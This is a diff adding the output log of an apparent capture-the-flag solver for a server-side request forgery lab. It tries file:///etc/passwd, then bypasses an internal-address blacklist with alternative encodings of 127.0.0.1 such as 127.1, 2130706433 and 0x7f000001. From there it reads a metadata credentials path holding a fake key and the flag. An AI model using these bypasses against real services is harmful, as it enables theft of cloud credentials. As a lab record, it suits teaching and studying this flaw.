@@ -1,0 +1,22 @@
+[*] Confirm the server makes outbound requests: an unresolvable host gives a network error
+    http://ssrf-probe.invalid/: (502, '{"error":"ConnectionError"}\n')
+[*] Non-http schemes are refused, so file:// and gopher:// are out
+    file:///etc/passwd: (400, '{"error":"only http/https"}\n')
+[*] Direct internal URLs are blocked by a blacklist
+    http://127.0.0.1:5002/: (400, '{"error":"internal addresses are not allowed"}\n')
+    http://localhost:5002/: (400, '{"error":"internal addresses are not allowed"}\n')
+[*] Alternative encodings of 127.0.0.1 that the blacklist doesn't list
+    127.1          -> 200 {"preview":"internal-metadata v1\n/latest/meta-data/\n","status":200}
+
+    2130706433     -> 200 {"preview":"internal-metadata v1\n/latest/meta-data/\n","status":200}
+
+    0x7f000001     -> 200 {"preview":"internal-metadata v1\n/latest/meta-data/\n","status":200}
+
+    017700000001   -> 200 {"preview":"internal-metadata v1\n/latest/meta-data/\n","status":200}
+
+    127.0.0.2      -> 502 {"error":"ConnectionError"}
+
+[*] Walk the metadata tree via 127.1
+    /latest/meta-data/: {"preview":"hostname\niam/\n","status":200}
+    /latest/meta-data/iam/security-credentials/web-role: {"preview":"{\"AccessKeyId\":\"AKIA-LAB-FAKE\",\"SecretAccessKey\":\"FLAG{127_dot_1_is_still_localhost}\"}\n","status":200}
+[+] FLAG: FLAG{127_dot_1_is_still_localhost}
